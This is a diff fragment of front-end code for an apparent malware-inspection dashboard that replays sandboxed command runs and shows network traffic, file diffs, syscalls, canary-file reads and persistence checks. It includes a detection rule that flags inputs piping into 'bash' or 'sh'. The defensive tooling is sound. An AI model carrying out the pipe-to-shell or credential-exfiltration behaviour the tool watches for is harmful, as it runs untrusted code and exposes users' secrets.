+                      ${r.blocked ? `<span class="verdict-badge badge-medium">SSRF BLOCKED</span>` : ''}
+                      ${r.rate_limited ? `<span class="verdict-badge badge-info">QUEUED</span>` : ''}
+                      ${!isLeak && !r.blocked && !r.rate_limited ? `<span class="mono" style="font-size:11px; color:var(--text-muted);">${formatBytes(r.res_bytes)}</span>` : ''}
+                    </td>
+                  </tr>
+                  <tr class="net-detail-row ${isLeak ? 'open' : ''}" id="netdet-${r.id}">
+                    <td colspan="5" class="net-detail-cell">
+                      <div class="http-inspect-grid">
+                        <div class="http-box">
+                          <div class="http-box-title"><span>Outbound Request (PID ${r.pid})</span><span>${formatBytes(r.req_bytes)}</span></div>
+                          <div style="white-space:pre-wrap; word-break:break-all;">${hlReq}</div>
+                        </div>
+                        <div class="http-box">
+                          <div class="http-box-title"><span>Response / Proxy Action</span><span>${formatBytes(r.res_bytes)}</span></div>
+                          <div style="white-space:pre-wrap; word-break:break-all;">${escapeHtml(r.res_body)}</div>
+                        </div>
+                      </div>
+                    </td>
+                  </tr>
+                `;
+              }).join('')}
+            </tbody>
+          </table>
+        </div>
+      `;
+    }
+
+    function setNetFilter(f) { netFilter = f; renderNetwork(); }
+    function toggleNetDetail(id) {
+      const row = document.getElementById(`netdet-${id}`);
+      if (row) row.classList.toggle('open');
+    }
+
+    function renderFsDiff() {
+      const pane = document.getElementById('itab-fsdiff');
+      const d = activeRun.fs_diff;
+      const inPathCount = d.created.filter(f => f.in_path).length;
+
+      const createdHtml = (fsFilter === 'all' || fsFilter === 'created') ? d.created.map(f => `
+        <div class="fs-entry">
+          <div class="fs-entry-head">
+            <span class="fs-path">${escapeHtml(f.path)}</span>
+            <div class="fs-meta">
+              <span class="verdict-badge badge-clean">CREATED</span>
+              ${f.executable ? '<span class="verdict-badge badge-medium">EXEC ' + f.mode + '</span>' : '<span class="mono">' + f.mode + '</span>'}
+              ${f.in_path ? '<span class="verdict-badge badge-critical">IN $PATH</span>' : ''}
+              <span class="tabular">${formatBytes(f.size)}</span>
+            </div>
+          </div>
+          <div style="padding:8px 12px; font-family:var(--font-mono); font-size:11px; color:var(--text-muted);">
+            sha256: ${escapeHtml(f.sha256)}
+          </div>
+        </div>
+      `).join('') : '';
+
+      const modifiedHtml = (fsFilter === 'all' || fsFilter === 'modified') ? d.modified.map(f => `
+        <div class="fs-entry">
+          <div class="fs-entry-head">
+            <span class="fs-path">${escapeHtml(f.path)}</span>
+            <div class="fs-meta">
+              <span class="verdict-badge badge-critical">MODIFIED</span>
+              <span class="tabular">${f.size_before.toLocaleString()} B → ${f.size_after.toLocaleString()} B</span>
+            </div>
+          </div>
+          <div class="diff-block">
+            ${f.diff.map(line => `<div class="diff-line ${line.type}">${escapeHtml(line.text)}</div>`).join('')}
+          </div>
+        </div>
+      `).join('') : '';
+
+      pane.innerHTML = `
+        <div class="filter-bar">
+          <div class="filter-pills">
+            <button class="filter-pill ${fsFilter === 'all' ? 'active' : ''}" onclick="setFsFilter('all')">All (${d.created.length + d.modified.length})</button>
+            <button class="filter-pill ${fsFilter === 'created' ? 'active' : ''}" onclick="setFsFilter('created')">Created (${d.created.length})</button>
+            <button class="filter-pill ${fsFilter === 'modified' ? 'active' : ''}" onclick="setFsFilter('modified')">Modified (${d.modified.length})</button>
+          </div>
+          <span class="mono" style="font-size:11px; color:${inPathCount ? 'var(--warn)' : 'var(--text-muted)'};">
+            ${inPathCount} new executable${inPathCount === 1 ? '' : 's'} in $PATH · mode:${d.mode}
+          </span>
+        </div>
+        ${modifiedHtml}
+        ${createdHtml}
+      `;
+    }
+
+    function setFsFilter(f) { fsFilter = f; renderFsDiff(); }
+
+    function renderSyscalls() {
+      const pane = document.getElementById('itab-syscalls');
+      const existingInput = document.getElementById('sysSearchInput');
+      const query = existingInput ? existingInput.value.trim().toLowerCase() : '';
+
+      const rows = activeRun.syscalls.filter(s => {
+        if (selectedPid && s.pid !== selectedPid) return false;
+        if (sysFilter === 'sensitive' && !s.sensitive) return false;
+        if (sysFilter === 'canary' && !s.canary_id) return false;
+        if (sysFilter === 'exec' && s.op !== 'execve') return false;
+        if (query && !`${s.op} ${s.path} ${s.pid} ${s.canary_id || ''}`.toLowerCase().includes(query)) return false;
+        return true;
+      });
+
+      pane.innerHTML = `
+        <div class="filter-bar">
+          <div class="filter-pills">
+            <button class="filter-pill ${sysFilter === 'all' ? 'active' : ''}" onclick="setSysFilter('all')">All</button>
+            <button class="filter-pill ${sysFilter === 'sensitive' ? 'active' : ''}" onclick="setSysFilter('sensitive')">Sensitive</button>
+            <button class="filter-pill ${sysFilter === 'canary' ? 'active' : ''}" onclick="setSysFilter('canary')">Canary Only</button>
+            <button class="filter-pill ${sysFilter === 'exec' ? 'active' : ''}" onclick="setSysFilter('exec')">execve</button>
+          </div>
+          <input type="text" class="search-input" id="sysSearchInput" value="${escapeHtml(query)}" placeholder="Search path, op, PID..." oninput="renderSyscalls()" />
+        </div>
+        ${selectedPid ? `<div class="mono" style="font-size:11px; color:var(--accent);">Filtered to PID ${selectedPid} · <a href="#" onclick="selectProcess(null); return false;" style="text-decoration:underline;">Show all PIDs</a></div>` : ''}
+        <div class="data-table-wrap">
+          <table class="data-table">
+            <thead>
+              <tr>
+                <th>Time</th>
+                <th>PID</th>
+                <th>Op</th>
+                <th>Target Path / Endpoint</th>
+                <th>Tag</th>
+              </tr>
+            </thead>
+            <tbody>
+              ${rows.length ? rows.map(s => `
+                <tr style="${s.canary_id ? 'background:var(--crit-tint);' : ''}">
+                  <td class="mono tabular" style="color:var(--text-muted);">${s.ts}</td>
+                  <td class="mono tabular" style="color:var(--info);">${s.pid}</td>
+                  <td class="mono" style="font-weight:600;">${s.op}</td>
+                  <td class="mono" style="word-break:break-all;">${escapeHtml(s.path)}</td>
+                  <td>
+                    ${s.canary_id ? `<span class="verdict-badge badge-critical">${s.canary_id}</span>` : (s.sensitive ? `<span class="verdict-badge badge-medium">SENSITIVE</span>` : '<span class="mono" style="color:var(--text-muted);">—</span>')}
+                  </td>
+                </tr>
+              `).join('') : `<tr><td colspan="5" style="text-align:center; padding:20px; color:var(--text-muted);">No syscall events match current filter.</td></tr>`}
+            </tbody>
+          </table>
+        </div>
+      `;
+    }
+
+    function setSysFilter(f) { sysFilter = f; renderSyscalls(); }
+
+    function renderSpecialChecks() {
+      const pane = document.getElementById('itab-checks');
+      const c = activeRun.checks;
+      const defs = [
+        {
+          title: 'Shell Startup Profile Modified (.bashrc / .zshrc)',
+          status: c.shell_rc_modified ? (activeRun.verdict === 'MALICIOUS' ? 'fail' : 'warn') : 'pass',
+          badge: c.shell_rc_modified ? 'MODIFIED' : 'CLEAN',
+          items: c.shell_rc_modified ? ['/home/max/.bashrc modified during execution (inspect OverlayFS Diff tab)'] : ['No modifications detected in user shell startup scripts.']
+        },
+        {
+          title: 'Executables & Binaries Installed',
+          status: c.binaries_installed.length ? (activeRun.verdict === 'MALICIOUS' ? 'fail' : 'warn') : 'pass',
+          badge: c.binaries_installed.length ? `${c.binaries_installed.length} INSTALLED` : 'NONE',
+          items: c.binaries_installed.length ? c.binaries_installed : ['No executable files created.']
+        },
+        {
+          title: 'Systemd / Cron Persistence Attempts',
+          status: c.systemd_enabled.length ? 'fail' : 'pass',
+          badge: c.systemd_enabled.length ? 'INTERCEPTED' : 'CLEAN',
+          items: c.systemd_enabled.length ? c.systemd_enabled.map(u => `systemctl --user enable ${u} (caught by shim)`) : ['Zero systemd unit or crontab modifications attempted.']
+        },
+        {
+          title: 'Privilege Escalation (sudo Shim)',
+          status: c.sudo_attempts.length ? 'fail' : 'pass',
+          badge: c.sudo_attempts.length ? 'DENIED' : 'NONE',
+          items: c.sudo_attempts.length ? c.sudo_attempts : ['No sudo or su privilege escalation invoked.']
+        },
+        {
+          title: 'Honeypot Canary Reads',
+          status: c.canary_reads.length ? 'fail' : 'pass',
+          badge: c.canary_reads.length ? `${c.canary_reads.length} READ` : 'INTACT',
+          items: c.canary_reads.length ? c.canary_reads : ['All 6 honeypot canary files remained untouched.']
+        },
+        {
+          title: 'Canary Token Exfiltration & Lingering Processes',
+          status: (c.canary_exfiltrated.length || c.lingering_processes.length) ? 'fail' : 'pass',
+          badge: c.canary_exfiltrated.length ? 'EXFILTRATED' : (c.lingering_processes.length ? 'DAEMON ACTIVE' : 'CLEAN'),
+          items: [
+            ...(c.canary_exfiltrated.length ? c.canary_exfiltrated.map(x => `Canary leak: ${x}`) : ['Zero canary tokens observed in outbound network traffic.']),
+            ...(c.lingering_processes.length ? c.lingering_processes.map(p => `Lingering PID ${p.pid}: ${p.cmd}`) : ['Zero background daemons survived exit.'])
+          ]
+        }
+      ];
+
+      pane.innerHTML = `<div class="checks-grid">${defs.map(d => `
+        <div class="check-card status-${d.status}">
+          <div class="check-card-head">
+            <span class="check-card-title">${d.title}</span>
+            <span class="verdict-badge ${d.status === 'fail' ? 'badge-critical' : (d.status === 'warn' ? 'badge-medium' : 'badge-clean')}">${d.badge}</span>
+          </div>
+          <ul class="check-evidence-list">
+            ${d.items.map(i => `<li>${escapeHtml(i)}</li>`).join('')}
+          </ul>
+        </div>
+      `).join('')}</div>`;
+    }
+
+    /* -----------------------------------------------------------------------
+       LIVE SSE REPLAY ENGINE
+       ----------------------------------------------------------------------- */
+    function runLiveReplay() {
+      if (isReplaying) {
+        stopReplay();
+        renderAll();
+        showToast('Replay stopped — full snapshot restored');
+        return;
+      }
+
+      // Check if user entered a brand-new custom command or script
+      const entered = inputMode === 'script'
+        ? document.getElementById('scriptTextarea').value.trim().split('\n').find(l => l.trim() && !l.trim().startsWith('#')) || 'bash uploaded-script.sh'
+        : document.getElementById('commandInput').value.trim();
+
+      if (entered && entered !== activeRun.input) {
+        if (entered.includes('kubectl') || entered.includes('dl.k8s.io')) {
+          activeRun = SCENARIOS.kubectl;
+        } else if (entered.includes('synteq') || entered.includes('npm ')) {
+          activeRun = SCENARIOS.synteq;
+        } else if (entered.includes('fastdev')) {
+          activeRun = SCENARIOS.fastdev;
+        } else {
+          // Synthesize a custom run based on the pasted command/script
+          const customRun = JSON.parse(JSON.stringify(SCENARIOS.synteq));
+          customRun.key = 'custom_' + Date.now();
+          customRun.run_id = 'run_01JCUS' + Math.random().toString(36).slice(2, 6).toUpperCase();
+          customRun.timestamp = 'Just now (UTC)';
+          customRun.input = entered;
+          customRun.verdict = entered.includes('| bash') || entered.includes('| sh') ? 'SUSPICIOUS' : 'CLEAN';
+          customRun.score = entered.includes('| bash') || entered.includes('| sh') ? 58 : 12;
+          customRun.summary = `Custom ${inputMode === 'script' ? 'script' : 'command'} inspected inside ephemeral Firecracker microVM. Streamed live PTY, syscalls, and OverlayFS diff.`;
+          customRun.terminal[1].html = `<span class="ansi-bold">$ ${escapeHtml(entered)}</span>`;
+          runHistory.unshift(customRun);
+          activeRun = customRun;
+        }
+      }
+
+      isReplaying = true;
+      const pill = document.getElementById('vmStatusPill');
+      pill.classList.add('live');
+      document.getElementById('vmStatusText').textContent = 'Streaming SSE…';
+      document.getElementById('replayBtnLabel').textContent = 'Stop Replay';
+
+      renderHistory();
+      renderVerdictStrip();
+      renderQuickChecks();
+
+      let termIdx = 0;
+      let procIdx = 0;
+      const totalTerm = activeRun.terminal.length;
+      const totalProc = activeRun.processes.length;
+
+      renderTerminal([], true);
+      renderProcesses([]);
+
+      replayTimer = setInterval(() => {
+        if (termIdx < totalTerm) {
+          termIdx++;
+          renderTerminal(activeRun.terminal.slice(0, termIdx), termIdx < totalTerm);
+          const targetProcs = Math.min(totalProc, Math.ceil((termIdx / totalTerm) * totalProc));
+          if (targetProcs > procIdx) {
+            procIdx = targetProcs;
+            renderProcesses(activeRun.processes.slice(0, procIdx));
+          }
+        } else {
+          stopReplay();
+          renderAll();
+          showToast(`SSE inspection complete — ${activeRun.verdict} (${activeRun.score}/100)`);
+        }
+      }, 280);
+    }
+
+    function stopReplay() {
+      if (replayTimer) {
+        clearInterval(replayTimer);
+        replayTimer = null;
+      }
+      isReplaying = false;
+      document.getElementById('vmStatusPill').classList.remove('live');
+      document.getElementById('vmStatusText').textContent = 'Firecracker · Ready';
+      document.getElementById('replayBtnLabel').textContent = 'Live SSE Replay';
+    }
+
+    function exportActiveRun() {
+      const payload = JSON.stringify(activeRun, null, 2);
+      const blob = new Blob([payload], { type: 'application/json' });
+      const url = URL.createObjectURL(blob);
+      const a = document.createElement('a');
+      a.href = url;
+      a.download = `${activeRun.run_id}-telemetry.json`;
+      a.click();
+      URL.revokeObjectURL(url);
+      showToast(`Exported ${activeRun.run_id}-telemetry.json`);
+    }
+
+    /* -----------------------------------------------------------------------
+       DESIGN SYSTEM SPEC: COLOR TOKENS TABLE
+       ----------------------------------------------------------------------- */
+    function renderColorTokenTables() {
+      const darkTokens = [
+        ['--bg-canvas', '#0B0D11', 'Deep carbon primary canvas'],
+        ['--bg-surface', '#12161D', 'Panel, topbar & card surface'],
+        ['--bg-elevated', '#181E27', 'Controls, chips & table headers'],
+        ['--bg-terminal', '#07090C', 'Obsidian PTY stream inset'],
+        ['--border-subtle', '#1F2733', '1px structural hairline divider'],
+        ['--text-primary', '#F3F6FA', 'High-contrast ink (15.8:1)'],
+        ['--text-secondary', '#9CA8BA', 'Secondary UI metadata (7.2:1)'],
+        ['--accent', '#FF5416', 'Cloudflare-warm vermilion CTA'],
+        ['--crit', '#F43F5E', 'Malicious verdict & canary leak'],
+        ['--warn', '#F59E0B', 'Low-risk / shim / rate-limit'],
+        ['--clean', '#10B981', 'Verified clean & intact canary'],
+        ['--info', '#38BDF8', 'Live telemetry & process PIDs']
+      ];
+      const lightTokens = [
+        ['--bg-canvas', '#F5F7FA', 'Calm architectural daylight canvas'],
+        ['--bg-surface', '#FFFFFF', 'Crisp white cards & topbar'],
+        ['--bg-elevated', '#F1F4F8', 'Subtle tinted controls & headers'],
+        ['--bg-terminal', '#0B0E14', 'Preserved obsidian PTY inset'],
+        ['--border-subtle', '#E3E8EF', '1px daylight hairline border'],
+        ['--text-primary', '#0D1117', 'Crisp charcoal ink (17.4:1)'],
+        ['--text-secondary', '#485466', 'Secondary readable copy (7.6:1)'],
+        ['--accent', '#E8460C', 'AA-tuned daylight vermilion'],
+        ['--crit', '#DC2626', 'High-contrast critical crimson'],
+        ['--warn', '#C27803', 'Accessible daylight amber'],
+        ['--clean', '#059669', 'Clean verified emerald'],
+        ['--info', '#0284C7', 'Daylight telemetry cyan-blue']
+      ];
+
+      function buildCard(title, badge, list) {
+        return `
+          <div class="token-card">
+            <div class="token-card-head">
+              <strong style="font-family:var(--font-display); font-size:13.5px;">${title}</strong>
+              <span class="mono" style="font-size:11px; color:var(--text-muted);">${badge}</span>
+            </div>
+            ${list.map(([v, hex, role]) => `
+              <div class="token-row" onclick="copyText('${hex}', 'Copied ${v}: ${hex}')" title="Click to copy ${hex}">
+                <span class="swatch-box" style="background:${hex};"></span>
+                <span class="token-var">${v}</span>
+                <span class="token-hex">${hex}</span>
+                <span class="token-role">${role}</span>
+              </div>
+            `).join('')}
+          </div>
+        `;
+      }
+
+      document.getElementById('colorTokensGrid').innerHTML =
+        buildCard('Dark Carbon Theme (Default)', 'data-theme="dark"', darkTokens) +
+        buildCard('Daylight Crisp Theme', 'data-theme="light"', lightTokens);
+    }
+
+    /* -----------------------------------------------------------------------
+       UTILITIES & INITIALIZATION
+       ----------------------------------------------------------------------- */
+    function formatBytes(b) {
+      if (b >= 1048576) return (b / 1048576).toFixed(2) + ' MB';
+      if (b >= 1024) return (b / 1024).toFixed(1) + ' KB';
+      return b + ' B';
+    }
+
+    function escapeHtml(str) {
+      return String(str).replace(/[&<>"']/g, m => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;' }[m]));
+    }
+
+    function stripHtml(html) {
+      const tmp = document.createElement('div');
+      tmp.innerHTML = html;
+      return tmp.textContent || tmp.innerText || '';
+    }
+
+    function copyText(text, msg) {
+      if (navigator.clipboard && navigator.clipboard.writeText) {
+        navigator.clipboard.writeText(text).then(() => showToast(msg)).catch(() => showToast(msg));
+      } else {
+        showToast(msg);
+      }
+    }
+
+    let toastTimer = null;
+    function showToast(message) {
+      const t = document.getElementById('toast');
+      t.textContent = message;
+      t.classList.add('show');
+      if (toastTimer) clearTimeout(toastTimer);
+      toastTimer = setTimeout(() => t.classList.remove('show'), 2300);
+    }
+
+    // Drag & drop support for .sh script composer
+    const dropWrap = document.getElementById('scriptDropWrap');
+    dropWrap.addEventListener('dragover', e => { e.preventDefault(); dropWrap.classList.add('dragover'); });
+    dropWrap.addEventListener('dragleave', () => dropWrap.classList.remove('dragover'));
+    dropWrap.addEventListener('drop', e => {
+      e.preventDefault();
+      dropWrap.classList.remove('dragover');
+      const file = e.dataTransfer.files && e.dataTransfer.files[0];
+      if (!file) return;
+      const reader = new FileReader();
+      reader.onload = () => {
+        document.getElementById('scriptTextarea').value = String(reader.result || '');
+        showToast(`Dropped ${file.name}`);
+      };
+      reader.readAsText(file);
+    });
+
+    // Boot
+    (function init() {
+      try {
+        const savedTheme = localStorage.getItem('perimeter_theme');
+        if (savedTheme === 'light' || savedTheme === 'dark') setTheme(savedTheme);
+      } catch (_) {}
+
+      renderColorTokenTables();
+      loadScenario('fastdev');
+
+      const hash = (window.location.hash || '').toLowerCase();
+      const params = new URLSearchParams(window.location.search);
+      if (hash === '#spec' || params.get('view') === 'spec') {
+        switchView('spec');
+      }
+    })();
+  </script>
+</body>
+</html>
